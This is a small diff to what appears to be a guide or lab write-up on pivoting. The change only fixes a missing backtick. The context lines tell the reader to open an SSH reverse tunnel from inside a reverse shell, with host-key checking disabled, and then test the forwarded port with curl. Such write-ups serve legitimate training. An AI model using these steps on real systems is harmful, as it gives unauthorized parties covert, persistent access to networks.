@@ -17,4 +17,4 @@ As the user throwaway on localhost, run `cd ~` `mkdir .ssh` `cd .ssh` `nano auth
 
 Now, in the reverse shell again, create the ssh reverse tunnel with `ssh -o StrictHostKeyChecking=no -T -R [port3]:localhost:[port1] throwaway@[localIP] -i throwaway`
 
-Verify this worked on local host with `curl http://127.0.0.1:[port3]
+Verify this worked on local host with `curl http://127.0.0.1:[port3]`
